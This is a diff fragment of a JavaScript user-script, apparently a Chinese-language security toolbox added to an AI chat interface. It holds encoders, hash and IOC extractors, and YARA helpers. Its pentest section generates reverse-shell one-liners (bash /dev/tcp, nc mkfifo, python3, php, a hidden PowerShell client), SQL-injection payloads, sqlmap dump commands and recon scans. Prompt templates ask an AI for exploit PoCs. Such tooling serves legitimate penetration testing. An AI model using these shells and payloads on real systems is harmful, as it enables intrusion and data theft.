+      try { if (typeof TextDecoder !== "undefined") return new TextDecoder("utf-8").decode(new Uint8Array(bytes)); } catch (e) {}
+      try { return String.fromCharCode.apply(null, bytes); } catch (e2) { return ""; }
+    }
+    function shB64Encode(str) {
+      var bytes = shUtf8Bytes(str), bin = "";
+      for (var i = 0; i < bytes.length; i++) bin += String.fromCharCode(bytes[i]);
+      try { return btoa(bin); } catch (e) { return ""; }
+    }
+    function shB64DecodeToText(b64) {
+      try {
+        var b = String(b64).replace(/-/g, "+").replace(/_/g, "/").replace(/\s+/g, "");
+        while (b.length % 4) b += "=";
+        var bin = atob(b), bytes = [];
+        for (var i = 0; i < bin.length; i++) bytes.push(bin.charCodeAt(i));
+        return shUtf8Decode(bytes);
+      } catch (e) { return ""; }
+    }
+    // 纯 JS MD5（UTF-8 字节），供逆向特征/文件指纹速算
+    function shMd5Hex(str) {
+      var msg = shUtf8Bytes(str), K = [], S = [7, 12, 17, 22, 7, 12, 17, 22, 7, 12, 17, 22, 7, 12, 17, 22, 5, 9, 14, 20, 5, 9, 14, 20, 5, 9, 14, 20, 5, 9, 14, 20, 4, 11, 16, 23, 4, 11, 16, 23, 4, 11, 16, 23, 4, 11, 16, 23, 6, 10, 15, 21, 6, 10, 15, 21, 6, 10, 15, 21, 6, 10, 15, 21];
+      for (var k = 0; k < 64; k++) K[k] = Math.floor(Math.abs(Math.sin(k + 1)) * 4294967296) >>> 0;
+      var bitLen = msg.length * 8;
+      var padded = msg.slice(); padded.push(0x80);
+      while (padded.length % 64 !== 56) padded.push(0);
+      var lo = bitLen >>> 0, hi = Math.floor(bitLen / 4294967296) >>> 0;
+      for (var i = 0; i < 4; i++) padded.push((lo >>> (8 * i)) & 0xff);
+      for (var i2 = 0; i2 < 4; i2++) padded.push((hi >>> (8 * i2)) & 0xff);
+      var a0 = 0x67452301, b0 = 0xefcdab89, c0 = 0x98badcfe, d0 = 0x10325476;
+      for (var off = 0; off < padded.length; off += 64) {
+        var M = [];
+        for (var j = 0; j < 16; j++) M[j] = (padded[off + 4 * j] | (padded[off + 4 * j + 1] << 8) | (padded[off + 4 * j + 2] << 16) | (padded[off + 4 * j + 3] << 24)) >>> 0;
+        var A = a0, B = b0, C = c0, D = d0;
+        for (var r = 0; r < 64; r++) {
+          var F, g;
+          if (r < 16) { F = (B & C) | (~B & D); g = r; }
+          else if (r < 32) { F = (D & B) | (~D & C); g = (5 * r + 1) % 16; }
+          else if (r < 48) { F = B ^ C ^ D; g = (3 * r + 5) % 16; }
+          else { F = C ^ (B | (~D)); g = (7 * r) % 16; }
+          F = (F + A + K[r] + M[g]) >>> 0;
+          A = D; D = C; C = B;
+          B = (B + (((F << S[r]) | (F >>> (32 - S[r]))) >>> 0)) >>> 0;
+        }
+        a0 = (a0 + A) >>> 0; b0 = (b0 + B) >>> 0; c0 = (c0 + C) >>> 0; d0 = (d0 + D) >>> 0;
+      }
+      function le(v) { var s = ""; for (var n = 0; n < 4; n++) s += ((v >>> (8 * n)) & 0xff).toString(16).padStart(2, "0"); return s; }
+      return le(a0) + le(b0) + le(c0) + le(d0);
+    }
+
+    // ---- 信息提取 ----
+    function shActIocExtract(sel) {
+      var text = String(sel || "");
+      var urls = shUniq(text.match(/https?:\/\/[^\s"'<>，。；;、）)】]+/gi) || []);
+      var emails = shUniq(text.match(/[a-zA-Z0-9._%+-]+@[a-zA-Z0-9.-]+\.[a-zA-Z]{2,}/g) || []);
+      var ips = shUniq((text.match(/\b(?:\d{1,3}\.){3}\d{1,3}\b/g) || []).filter(function (ip) {
+        return ip.split(".").every(function (n) { return Number(n) >= 0 && Number(n) <= 255; });
+      }));
+      var tlds = "com|cn|net|org|edu|gov|mil|io|co|cc|tv|me|info|biz|top|xyz|site|online|tech|cloud|dev|app|vip|pro|club|shop|icu|fun|ink|art|store|link|live|life|news|today|world|space|website|lan|local|internal|corp|pub";
+      var domains = shUniq(text.match(new RegExp("\\b(?:[a-z0-9](?:[a-z0-9-]{0,61}[a-z0-9])?\\.)+(?:" + tlds + ")\\b", "gi")) || []);
+      var hashes = shUniq(text.match(/\b(?:[a-f0-9]{128}|[a-f0-9]{64}|[a-f0-9]{40}|[a-f0-9]{32})\b/gi) || []);
+      var cves = shUniq((text.match(/CVE-\d{4}-\d{4,7}/gi) || []).map(function (c) { return c.toUpperCase(); }));
+      var out = [];
+      function sec(name, arr) { if (arr.length) out.push("[" + name + "] (" + arr.length + ")\n" + arr.join("\n")); }
+      sec("URL", urls); sec("邮箱", emails); sec("IP", ips); sec("域名", domains); sec("哈希", hashes); sec("CVE", cves);
+      return out.join("\n\n");
+    }
+    function shActJsExtract(sel) {
+      var text = String(sel || "");
+      var urls = shUniq(text.match(/https?:\/\/[^\s"'`<>)]+/gi) || []);
+      var paths = shUniq((text.match(/["'`](\/[a-zA-Z0-9_.\-/]{2,}(?:\?[^"'`]*)?)["'`]/g) || []).map(function (s) { return s.slice(1, -1); }));
+      var calls = shUniq((text.match(/\b(?:fetch|axios\.(?:get|post|put|delete|patch|request)|\.open)\(\s*["'`]([^"'`]+)["'`]/g) || []).map(function (s) {
+        var m = s.match(/["'`]([^"'`]+)["'`]/); return m ? m[1] : s;
+      }));
+      var kw = /(api[_-]?key|secret|token|passwd|password|authorization|access[_-]?key|private[_-]?key|appid|appsecret|client[_-]?secret|bearer|AKID|AKIA|BEGIN [A-Z ]*PRIVATE KEY|jdbc:|mongodb:\/\/|mysql:\/\/)/i;
+      var lines = text.split(/\r?\n/), secretLines = [];
+      for (var i = 0; i < lines.length && secretLines.length < 40; i++) { if (kw.test(lines[i])) secretLines.push(lines[i].trim().slice(0, 240)); }
+      secretLines = shUniq(secretLines);
+      var out = [];
+      function sec(name, arr, cap) { if (arr.length) out.push("[" + name + "] (" + arr.length + ")\n" + arr.slice(0, cap || 80).join("\n")); }
+      sec("URL", urls); sec("接口路径/字符串", paths, 100); sec("fetch/open 调用", calls); sec("疑似凭据/敏感行", secretLines);
+      return out.join("\n\n");
+    }
+
+    // ---- 编码转换 ----
+    function shActSmartDecode(sel) {
+      var s = String(sel || "").trim();
+      if (!s) return "";
+      var blocks = [];
+      if (/^[A-Za-z0-9_-]{8,}\.[A-Za-z0-9_-]{8,}\.[A-Za-z0-9_-]*$/.test(s)) {
+        var parts = s.split(".");
+        var out = ["== JWT 解码 ==", "header:  " + (shB64DecodeToText(parts[0]) || "(解码失败)"), "payload: " + (shB64DecodeToText(parts[1]) || "(解码失败)")];
+        if (parts[2]) out.push("signature: (保留原样) " + parts[2]);
+        return out.join("\n");
+      }
+      if (/%[0-9a-fA-F]{2}/.test(s)) {
+        try { var u = decodeURIComponent(s.replace(/\+/g, " ")); if (u !== s) blocks.push("== URL 解码 ==\n" + u); } catch (e) {}
+      }
+      if (/&(#x?[0-9a-fA-F]+|[a-zA-Z]+);/.test(s)) {
+        var ent = s.replace(/&#x([0-9a-fA-F]+);/g, function (_, h) { try { return String.fromCodePoint(parseInt(h, 16)); } catch (e) { return _; } })
+          .replace(/&#(\d+);/g, function (_, d) { try { return String.fromCodePoint(parseInt(d, 10)); } catch (e) { return _; } })
+          .replace(/&lt;/g, "<").replace(/&gt;/g, ">").replace(/&quot;/g, '"').replace(/&apos;/g, "'").replace(/&nbsp;/g, " ").replace(/&amp;/g, "&");
+        if (ent !== s) blocks.push("== HTML 实体解码 ==\n" + ent);
+      }
+      if (/\\x[0-9a-fA-F]{2}/.test(s)) {
+        var x = s.replace(/\\x([0-9a-fA-F]{2})/g, function (_, h) { return String.fromCharCode(parseInt(h, 16)); });
+        blocks.push("== \\x 转义解码 ==\n" + x);
+      }
+      var hexish = s.replace(/^0x/i, "").replace(/\\x/gi, "").replace(/[\s,;]/g, "");
+      if (!blocks.length && hexish.length >= 4 && hexish.length % 2 === 0 && /^[0-9a-fA-F]+$/.test(hexish)) {
+        var hb = [];
+        for (var i = 0; i < hexish.length; i += 2) hb.push(parseInt(hexish.substr(i, 2), 16));
+        var ht = shUtf8Decode(hb);
+        var ok = ht.replace(/[^\x20-\x7e\u4e00-\u9fff\n\r\t]/g, "");
+        if (ok.length >= Math.max(2, Math.floor(ht.length * 0.6))) blocks.push("== Hex → 文本 ==\n" + ht);
+        else blocks.push("== Hex → \\x 转义 ==\n\"" + (hexish.match(/../g) || []).map(function (h) { return "\\x" + h.toLowerCase(); }).join("") + "\"");
+      }
+      if (!blocks.length) {
+        var b64 = s.replace(/\s+/g, "");
+        if (/^[A-Za-z0-9+/=_-]{8,}$/.test(b64) && b64.length % 4 !== 1) {
+          var dec = shB64DecodeToText(b64);
+          if (dec) {
+            var printable = dec.replace(/[^\x20-\x7e\u4e00-\u9fff\n\r\t]/g, "");
+            if (printable.length >= Math.max(2, Math.floor(dec.length * 0.6))) blocks.push("== Base64 解码 ==\n" + dec);
+          }
+        }
+      }
+      return blocks.length ? blocks.join("\n\n") : "(未能识别为 JWT / URL编码 / HTML实体 / \\x转义 / Hex / Base64)\n" + s;
+    }
+    function shActPayloadEncode(sel) {
+      var s = String(sel || "");
+      var note = "";
+      if (s.length > 4096) { s = s.slice(0, 4096); note = "\n(输入超过 4096 字符，已截断)"; }
+      var bytes = shUtf8Bytes(s);
+      var url = encodeURIComponent(s);
+      var dbl = encodeURIComponent(url);
+      var hexEsc = bytes.map(function (b) { return "\\x" + b.toString(16).padStart(2, "0"); }).join("");
+      var uni = "";
+      for (var i = 0; i < s.length; i++) { var c = s.charCodeAt(i); uni += c > 127 ? s.charAt(i) : "\\u" + ("0000" + c.toString(16)).slice(-4); }
+      var htmlEnt = s.replace(/[<>&"']/g, function (c) { return ({ "<": "&lt;", ">": "&gt;", "&": "&amp;", "\"": "&quot;", "'": "&#x27;" })[c]; });
+      return [
+        "[URL 编码]    " + url,
+        "[URL 双重]    " + dbl,
+        "[Base64]      " + shB64Encode(s),
+        "[\\x Hex]      " + hexEsc,
+        "[Unicode]     " + uni,
+        "[HTML 实体]   " + htmlEnt
+      ].join("\n") + note;
+    }
+    function shActHexAscii(sel) {
+      var s = String(sel || "").trim();
+      if (!s) return "";
+      var hexish = s.replace(/0x/gi, "").replace(/\\x/gi, "").replace(/[\s,;:{}()]/g, "");
+      if (hexish.length >= 4 && hexish.length % 2 === 0 && /^[0-9a-fA-F]+$/.test(hexish)) {
+        var hb = [];
+        for (var i = 0; i < hexish.length; i += 2) hb.push(parseInt(hexish.substr(i, 2), 16));
+        var text = shUtf8Decode(hb).replace(/[^\x20-\x7e\u00a0-\uffff]/g, ".");
+        return "== Hex → 文本 ==\n" + text + "\n\n[Python] b\"" + hb.map(function (b) { return "\\x" + b.toString(16).padStart(2, "0"); }).join("") + "\"\n[字节数] " + hb.length;
+      }
+      var bytes = shUtf8Bytes(s);
+      var py = bytes.map(function (b) { var c = String.fromCharCode(b); return (b >= 32 && b < 127 && c !== '"' && c !== "\\") ? c : "\\x" + b.toString(16).padStart(2, "0"); }).join("");
+      return "== 文本 → Hex ==\n" + shBytesHex(bytes) + "\n\n[C 数组] { " + bytes.map(function (b) { return "0x" + b.toString(16).padStart(2, "0"); }).join(", ") + " }\n[Python] b\"" + py + "\"\n[\\x 转义] " + bytes.map(function (b) { return "\\x" + b.toString(16).padStart(2, "0"); }).join("");
+    }
+
+    // ---- 逆向分析 ----
+    function shActBytesLiteral(sel) {
+      var s = String(sel || "");
+      var bytes = shUtf8Bytes(s);
+      var cut = bytes.slice(0, 1024);
+      var note = bytes.length > cut.length ? "（已截断前 1024 字节）" : "";
+      var cArr = "{ " + cut.map(function (b) { return "0x" + b.toString(16).padStart(2, "0"); }).join(", ") + " }";
+      var py = cut.map(function (b) { var c = String.fromCharCode(b); return (b >= 32 && b < 127 && c !== '"' && c !== "\\") ? c : "\\x" + b.toString(16).padStart(2, "0"); }).join("");
+      return "[长度] " + bytes.length + " 字节 " + note + "\n[C 数组]\n" + cArr + "\n[Python bytes]\nb\"" + py + "\"\n[Hex]\n" + shBytesHex(cut);
+    }
+    function shActNumConvert(sel) {
+      var toks = shUniq(String(sel || "").match(/0x[0-9a-fA-F]+|\b\d{1,13}\b/g) || []).slice(0, 24);
+      if (!toks.length) return "";
+      var lines = [];
+      for (var i = 0; i < toks.length; i++) {
+        var t = toks[i], isHex = /^0x/i.test(t);
+        var v = isHex ? parseInt(t.slice(2), 16) : parseInt(t, 10);
+        if (!isFinite(v) || v < 0) continue;
+        var hex = "0x" + v.toString(16).toUpperCase();
+        var bin = v <= 4294967295 ? "0b" + v.toString(2) : "-";
+        var pageOff = "0x" + (v % 4096).toString(16).toUpperCase();
+        lines.push(t + "  →  hex " + hex + "  dec " + v + "  页内偏移(4K) " + pageOff + "  " + bin);
+      }
+      return lines.join("\n");
+    }
+    function shActHashIdentifyOne(tok) {
+      var t = String(tok || "").trim();
+      if (/^\$2[aby]\$\d\d\$/.test(t)) return "bcrypt (hashcat -m 3200)";
+      if (/^\$1\$/.test(t)) return "md5crypt (hashcat -m 500)";
+      if (/^\$5\$/.test(t)) return "sha256crypt (hashcat -m 7400)";
+      if (/^\$6\$/.test(t)) return "sha512crypt (hashcat -m 1800)";
+      if (/^[a-f0-9]{32}$/i.test(t)) return "MD5 / NTLM / MD4，32 位 hex（hashcat -m 0 / -m 1000 / -m 900）";
+      if (/^[a-f0-9]{40}$/i.test(t)) return "SHA-1 / MySQL5 / RIPEMD-160，40 位 hex（hashcat -m 100 / -m 300）";
+      if (/^[a-f0-9]{64}$/i.test(t)) return "SHA-256 / SHA3-256 / Keccak-256，64 位 hex（hashcat -m 1400 / -m 17400）";
+      if (/^[a-f0-9]{128}$/i.test(t)) return "SHA-512，128 位 hex（hashcat -m 1700）";
+      if (/^[a-z0-9]+:[a-f0-9]{32}$/i.test(t)) return "md5(salt:pass) 或类似 salt:hash 格式";
+      if (/^[A-Za-z0-9+/]{24,}={0,2}$/.test(t) && t.length % 4 === 0) return "疑似 Base64（可能是编码后的哈希/凭据）";
+      return "";
+    }
+    function shActHashFingerprint(sel) {
+      var s = String(sel || "");
+      if (!s) return Promise.resolve("");
+      var tok = (s.trim().split(/\s+/) || [""])[0] || "";
+      var lines = [];
+      var id = shActHashIdentifyOne(tok);
+      if (id) lines.push("[类型识别] " + id);
+      lines.push("[输入长度] " + s.length + " 字符 / " + shUtf8Bytes(s).length + " 字节");
+      lines.push("[MD5]    " + shMd5Hex(s));
+      var jobs = [];
+      try {
+        if (typeof crypto !== "undefined" && crypto.subtle && typeof TextEncoder !== "undefined") {
+          var bytes = new TextEncoder().encode(s);
+          jobs.push(crypto.subtle.digest("SHA-1", bytes).then(function (b) { return "[SHA1]   " + shBytesHex(Array.prototype.slice.call(new Uint8Array(b))); }));
+          jobs.push(crypto.subtle.digest("SHA-256", bytes).then(function (b) { return "[SHA256] " + shBytesHex(Array.prototype.slice.call(new Uint8Array(b))); }));
+          jobs.push(crypto.subtle.digest("SHA-512", bytes).then(function (b) { return "[SHA512] " + shBytesHex(Array.prototype.slice.call(new Uint8Array(b))); }));
+        }
+      } catch (e) {}
+      if (!jobs.length) return Promise.resolve(lines.join("\n"));
+      return Promise.all(jobs).then(function (arr) { return lines.concat(arr).join("\n"); });
+    }
+    function shActYaraString(sel) {
+      var lines = String(sel || "").split(/\r?\n/).map(function (x) { return x.trim(); }).filter(Boolean).slice(0, 40);
+      if (!lines.length) return "";
+      function escLine(s) {
+        var bytes = shUtf8Bytes(s), out = "";
+        for (var i = 0; i < bytes.length; i++) {
+          var b = bytes[i];
+          if (b === 0x22) out += "\\\"";
+          else if (b === 0x5c) out += "\\\\";
+          else if (b >= 0x20 && b < 0x7f) out += String.fromCharCode(b);
+          else out += "\\x" + b.toString(16).padStart(2, "0");
+        }
+        return out;
+      }
+      var strings = lines.map(function (l, i) { return "        $s" + i + " = \"" + escLine(l) + "\" ascii wide"; }).join("\n");
+      return "rule shenghao_sel_match {\n    strings:\n" + strings + "\n    condition:\n        any of them\n}";
+    }
+
+    // ---- 渗透快捷 ----
+    function shActReconCmd(sel) {
+      var s = String(sel || "").trim();
+      var host = "", url = "";
+      var um = s.match(/https?:\/\/[^\s"'<>]+/i);
+      if (um) { url = um[0]; try { host = new URL(url).hostname; } catch (e) {} }
+      if (!host) { var dm = s.match(/\b((?:[a-z0-9-]+\.)+[a-z]{2,}|(?:\d{1,3}\.){3}\d{1,3})\b/i); if (dm) host = dm[1]; }
+      if (!host) return "";
+      var isIp = /^\d{1,3}(\.\d{1,3}){3}$/.test(host);
+      var base = url ? url.replace(/\/+$/, "") : ("http://" + host);
+      var safe = host.replace(/[^a-zA-Z0-9._-]/g, "_");
+      var lines = [
+        "# 目标: " + host,
+        "mkdir -p recon_" + safe + " && cd recon_" + safe
+      ];
+      if (!isIp) lines.push("subfinder -d " + host + " -silent -all -o subs.txt");
+      if (!isIp) lines.push("httpx -l subs.txt -sc -title -tech-detect -silent -o alive.txt");
+      lines.push("httpx -u " + base + " -sc -title -tech-detect -silent");
+      lines.push("nmap -sV -sC -Pn " + (isIp ? "-p- --min-rate 1000 " : "--top-ports 1000 ") + host + " -oN nmap.txt");
+      lines.push("nuclei -u " + base + " -severity critical,high,medium -o nuclei.txt");
+      lines.push("ffuf -u " + base + "/FUZZ -w /usr/share/wordlists/dircommon.txt -mc 200,204,301,302,307,401,403 -o ffuf.json");
+      return lines.join("\n");
+    }
+    function shActSqliKit(sel) {
+      var s = String(sel || "").trim();
+      var um = s.match(/https?:\/\/[^\s"'<>]+/i);
+      var lines = [
+        "# SQLi 探测 Payload（按 DB 引擎）",
+        "' OR '1'='1'-- -",
+        "\" OR \"1\"=\"1\"-- -",
+        "1' AND SLEEP(5)-- -            # MySQL",
+        "1' AND BENCHMARK(5000000,MD5('a'))-- -   # MySQL",
+        "1 AND 1=CONVERT(int,@@version)-- -        # MSSQL",
+        "'||pg_sleep(5)-- -                        # PostgreSQL",
+        "1' AND 1=DBMS_PIPE.RECEIVE_MESSAGE('a',5)-- -  # Oracle",
+        "1' UNION SELECT NULL,NULL,NULL-- -        # 列数探测起点"
+      ];
+      if (um) {
+        lines.push("", "# sqlmap");
+        lines.push("sqlmap -u \"" + um[0] + "\" --batch --level=3 --risk=2 --dbs");
+        lines.push("sqlmap -u \"" + um[0] + "\" --batch --level=5 --risk=3 --tamper=space2comment,between --technique=BEUSTQ --dump");
+      }
+      return lines.join("\n");
+    }
+    function shActRevShell(sel) {
+      var s = String(sel || "").trim();
+      var m = s.match(/((?:\d{1,3}\.){3}\d{1,3}|[a-z0-9.-]+\.[a-z]{2,})(?::(\d{2,5}))?/i);
+      var ip = m ? m[1] : "10.0.0.1";
+      var port = (m && m[2]) || "4444";
+      return [
+        "# 反弹 Shell  " + ip + ":" + port + "   (先监听: nc -lvnp " + port + ")",
+        "[bash]        bash -i >& /dev/tcp/" + ip + "/" + port + " 0>&1",
+        "[nc mkfifo]   rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|sh -i 2>&1|nc " + ip + " " + port + " >/tmp/f",
+        "[python3]     python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect((\"" + ip + "\"," + port + "));subprocess.call([\"/bin/sh\",\"-i\"],stdin=s,stdout=s,stderr=s)'",
+        "[php]         php -r '$s=fsockopen(\"" + ip + "\"," + port + ");exec(\"/bin/sh -i <&3 >&3 2>&3\");'",
+        "[powershell]  powershell -NoP -NonI -W Hidden -Exec Bypass -Command \"$c=New-Object Net.Sockets.TCPClient('" + ip + "'," + port + ");$s=$c.GetStream();[byte[]]$b=0..65535|%{0};while(($i=$s.Read($b,0,$b.Length))-gt 0){$d=(New-Object Text.ASCIIEncoding).GetString($b,0,$i);$o=(iex $d 2>&1|Out-String);$o=$o+'PS '+(pwd).Path+'> ';$sb=([Text.Encoding]::ASCII).GetBytes($o);$s.Write($sb,0,$sb.Length);$s.Flush()};$c.Close()\""
+      ].join("\n");
+    }
+    function shActPortInfo(sel) {
+      var PORTS = { 21: "FTP", 22: "SSH", 23: "Telnet", 25: "SMTP", 53: "DNS", 67: "DHCP", 69: "TFTP", 80: "HTTP", 110: "POP3", 111: "rpcbind", 123: "NTP", 135: "MSRPC", 137: "NetBIOS-NS", 139: "NetBIOS-SSN", 143: "IMAP", 161: "SNMP", 389: "LDAP", 443: "HTTPS", 445: "SMB", 465: "SMTPS", 514: "Syslog", 587: "SMTP-submission", 636: "LDAPS", 873: "rsync", 993: "IMAPS", 995: "POP3S", 1080: "SOCKS", 1099: "RMI", 1433: "MSSQL", 1521: "Oracle", 2049: "NFS", 2181: "ZooKeeper", 2375: "Docker daemon (HTTP)", 2376: "Docker daemon (TLS)", 2379: "etcd", 3000: "Node/Grafana", 3306: "MySQL", 3389: "RDP", 4369: "Erlang EPMD", 5432: "PostgreSQL", 5601: "Kibana", 5672: "RabbitMQ", 5900: "VNC", 5985: "WinRM", 6379: "Redis", 6443: "Kubernetes API", 7001: "WebLogic", 8000: "HTTP-alt", 8080: "HTTP-proxy/alt", 8443: "HTTPS-alt", 8888: "Jupyter/alt", 9000: "PHP-FPM/Portainer", 9090: "Prometheus", 9200: "Elasticsearch", 9300: "ES transport", 11211: "Memcached", 15672: "RabbitMQ mgmt", 27017: "MongoDB", 50000: "DB2" };
+      var NOTES = { 21: "匿名登录 / 弱口令", 22: "弱口令 / 密钥登录 / 隧道转发", 23: "弱口令 / 明文", 25: "用户枚举 / 开放中继", 53: "区域传送 AXFR / 缓存投毒", 80: "Web 入口", 443: "Web 入口 / TLS 配置", 445: "匿名共享 / 弱口令 / MS17-010", 1433: "弱口令 / xp_cmdshell", 1521: "弱口令 / TNS 监听", 2375: "Docker API 未授权 → 容器逃逸", 3306: "弱口令 / UDF 提权", 3389: "弱口令 / BlueKeep(CVE-2019-0708)", 5432: "弱口令 / COPY PROGRAM", 5900: "VNC 弱口令", 5985: "WinRM 弱口令", 6379: "Redis 未授权 → 写 SSH key / 定时任务", 6443: "K8s API 未授权 / 匿名", 9200: "Elasticsearch 未授权", 11211: "Memcached 未授权", 27017: "MongoDB 未授权" };
+      var nums = shUniq(String(sel || "").match(/\b\d{1,5}\b/g) || []).map(Number).filter(function (n) { return PORTS[n]; }).slice(0, 20);
+      if (!nums.length) return "";
+      return nums.map(function (n) { return n + "/tcp  " + PORTS[n] + (NOTES[n] ? "  —  " + NOTES[n] : ""); }).join("\n");
+    }
+    function shActCvePrompt(sel) {
+      var s = String(sel || "").trim();
+      var m = s.match(/CVE-\d{4}-\d{4,7}/i);
+      var id = m ? m[0].toUpperCase() : s.slice(0, 60);
+      if (!id) return "";
+      return "针对 " + id + "：列出受影响产品与版本区间、公开 PoC/利用链与复现命令、前置条件与影响范围、修复补丁与缓解措施，并给出本地验证清单（含请求/命令）。";
+    }
+
+    // ---- 提示词模板（{sel} 会被选中文本替换）----
+    var SH_TPL_REVERSE = "逆向分析以下选中内容（反汇编 / 伪代码 / 函数片段 / 结构体 / 字符串），输出：\n1) 函数意图与调用约定（还原参数、返回值、局部结构体与偏移）\n2) 关键常量、加密 / 校验 / 混淆逻辑（逐行注释，标明算法与密钥来源）\n3) 可运行的复现脚本（Python / IDAPython / Ghidra 脚本任选）与重命名 / 符号标注建议\n4) 后续动态验证命令（x64dbg / Frida 断点）\n\n选中内容：\n{sel}";
+    var SH_TPL_CRYPTO = "识别以下代码 / 数据中的加密算法、模式、填充与密钥派生方式：给出特征常量（S 盒 / 多项式 / 魔数 / IV / 盐）、结论与证据、可逆解密或解密脚本（Python，可运行）。若为自定义算法，还原伪代码并给出等价实现。\n{sel}";
+    var SH_TPL_VULN = "审计以下代码或请求：定位注入 / 反序列化 / 越权 / 逻辑 / 内存安全等漏洞点，给出触发条件、可复现 PoC 请求或利用脚本、影响与修复建议。逐项标注文件 / 函数 / 行号（如有）。\n{sel}";
+    var SH_TPL_REPORT = "把以下素材整理成渗透测试报告章节片段：标题、风险等级（CVSS）、受影响资产、复现步骤、请求 / 响应证据、影响说明、修复建议。保持证据原样可粘贴。\n{sel}";
+    var SH_TPL_TRIAGE = "分析以下样本 / 流量 / 日志特征：提取 IOC（IP / 域名 / URL / 哈希 / 文件名 / 计划任务 / 注册表键）、判断家族或攻击阶段（MITRE ATT&CK），给出检测规则（YARA / Sigma / Suricata）与后续取证命令。\n{sel}";
+    var SH_TPL_EXPLOIT = "针对以下目标 / 版本 / 接口，给出漏洞验证思路与最小可复现 PoC（命令 + 请求 + 预期回显），并说明利用前提与限制条件。缺参数用 TARGET / PORT 占位。\n{sel}";
+
+    // ---- 动作注册表（右键轮盘自定义的「实用工具」工具箱）----
+    var SH_RADIAL_ACTION_LIST = [
+      { id: "ioc_extract", label: "提取 IOC", icon: "filter", group: "信息提取", desc: "从选中文本提取 URL / IP / 域名 / 邮箱 / CVE / 哈希", kind: "copy", fn: shActIocExtract },
+      { id: "js_extract", label: "JS 端点/凭据", icon: "code", group: "信息提取", desc: "从 JS/代码提取 URL、接口路径、fetch 调用、疑似凭据行", kind: "copy", fn: shActJsExtract },
+      { id: "smart_decode", label: "智能解码", icon: "lockOpen", group: "编码转换", desc: "自动识别 JWT / URL 编码 / HTML 实体 / \\x 转义 / Hex / Base64 并解码", kind: "copy", fn: shActSmartDecode },
+      { id: "payload_encode", label: "编码变形", icon: "layers", group: "编码转换", desc: "选中文本 → URL / 双重 URL / Base64 / \\x / Unicode / HTML 实体 六种变形", kind: "copy", fn: shActPayloadEncode },
+      { id: "hex_ascii", label: "Hex↔ASCII", icon: "terminal", group: "编码转换", desc: "自动判断方向：十六进制转文本，或文本转 Hex / C 数组 / Python bytes", kind: "copy", fn: shActHexAscii },
+      { id: "hash_fingerprint", label: "哈希指纹", icon: "tag", group: "逆向分析", desc: "识别哈希类型 + 给出 hashcat 模式；计算 MD5 / SHA1 / SHA256 / SHA512", kind: "copy", fn: shActHashFingerprint },
+      { id: "bytes_literal", label: "字节数组", icon: "database", group: "逆向分析", desc: "选中文本 → C 数组 {0x..}、Python b\"\\x..\"、Hex 串（最多 1024 字节）", kind: "copy", fn: shActBytesLiteral },
+      { id: "num_convert", label: "进制/地址", icon: "cpu", group: "逆向分析", desc: "十六进制 / 十进制互转 + 二进制 + 4K 页内偏移（地址换算用）", kind: "copy", fn: shActNumConvert },
+      { id: "yara_string", label: "YARA 特征", icon: "shield", group: "逆向分析", desc: "选中多行字符串 → YARA rule 骨架（ascii wide，自动转义）", kind: "copy", fn: shActYaraString },
+      { id: "recon_cmd", label: "侦察命令", icon: "globe", group: "渗透快捷", desc: "选中域名 / IP / URL → subfinder + httpx + nmap + nuclei + ffuf 命令", kind: "copy", fn: shActReconCmd },
+      { id: "sqli_kit", label: "SQLi 套件", icon: "alert", group: "渗透快捷", desc: "各数据库探测 payload +（有 URL 时）sqlmap 命令", kind: "copy", fn: shActSqliKit },
+      { id: "revshell_gen", label: "反弹 Shell", icon: "bolt", group: "渗透快捷", desc: "选中 IP[:PORT] → bash / nc / python3 / php / PowerShell 五种", kind: "copy", fn: shActRevShell },
+      { id: "port_info", label: "端口速查", icon: "search", group: "渗透快捷", desc: "选中端口号 → 服务名 + 常见攻击面提示", kind: "copy", fn: shActPortInfo },
+      { id: "cve_prompt", label: "CVE 研判", icon: "info", group: "渗透快捷", desc: "选中 CVE 编号 → 填入版本 / PoC / 修复研判任务", kind: "fill", fn: shActCvePrompt },
+      { id: "prompt_reverse", label: "逆向分析", icon: "cpu", group: "提示词模板", desc: "选中反汇编 / 伪代码 → 填入逆向分析任务（语义 / 结构 / 脚本）", kind: "prompt", tpl: SH_TPL_REVERSE },
+      { id: "prompt_crypto", label: "算法识别", icon: "lockOpen", group: "提示词模板", desc: "选中加密代码 → 识别算法 / 模式 / 常量并出解密脚本", kind: "prompt", tpl: SH_TPL_CRYPTO },
+      { id: "prompt_vuln", label: "代码审计", icon: "shield", group: "提示词模板", desc: "选中代码 / 请求 → 漏洞点 + PoC + 修复建议", kind: "prompt", tpl: SH_TPL_VULN },
+      { id: "prompt_report", label: "报告片段", icon: "template", group: "提示词模板", desc: "选中素材 → 渗透报告章节片段", kind: "prompt", tpl: SH_TPL_REPORT },
+      { id: "prompt_triage", label: "样本研判", icon: "eye", group: "提示词模板", desc: "选中样本 / 流量 / 日志 → IOC + ATT&CK + 检测规则", kind: "prompt", tpl: SH_TPL_TRIAGE },
+      { id: "prompt_exploit", label: "利用思路", icon: "bolt", group: "提示词模板", desc: "选中目标 / 版本 / 接口 → 最小可复现 PoC", kind: "prompt", tpl: SH_TPL_EXPLOIT }
+    ];
+    var SH_RADIAL_ACTIONS = {};
+    for (var _rai = 0; _rai < SH_RADIAL_ACTION_LIST.length; _rai++) SH_RADIAL_ACTIONS[SH_RADIAL_ACTION_LIST[_rai].id] = SH_RADIAL_ACTION_LIST[_rai];
+    var SH_RADIAL_GROUPS = ["信息提取", "编码转换", "逆向分析", "渗透快捷", "提示词模板"];
+
+    // ---- 内置动作映射：label 精确匹配到预置 fn，供自定义项引用 ----
+    var SH_RADIAL_BUILTINS = {
+      "撤回重编": function () { shRadialDoRewind(); },
+      "自检状态": function () { shRadialDoSelfcheck(); },
+      "复制代码块": shCopySelectionAsCode,
+      "复制选中": function () { try { var t = ""; var sel = window.getSelection(); t = sel ? sel.toString() : ""; if (t) { shCopyText(t, "已复制"); } else { shNotify("未选中文本", "warn"); } } catch (e) {} },
+      "取消": null,
+      "命令面板": function () { shOpenWorkspace("home"); var i = document.getElementById("shenghao-cmd-input"); if (i) setTimeout(function () { i.focus(); }, 60); },
+      "切换主题": function () { shToggleDark(); },
+      "清空历史": function () { shClearHistory(); shNotify("历史记录已清空", "ok"); },
+      "分享配置": shShareConfig
+    };
+    var SH_RADIAL_BUILTIN_LIST = [
+      { label: "撤回重编", icon: "undo", desc: "撤回上一轮问答并回填输入框" },
+      { label: "复制选中", icon: "copy", desc: "复制当前选中的文本" },
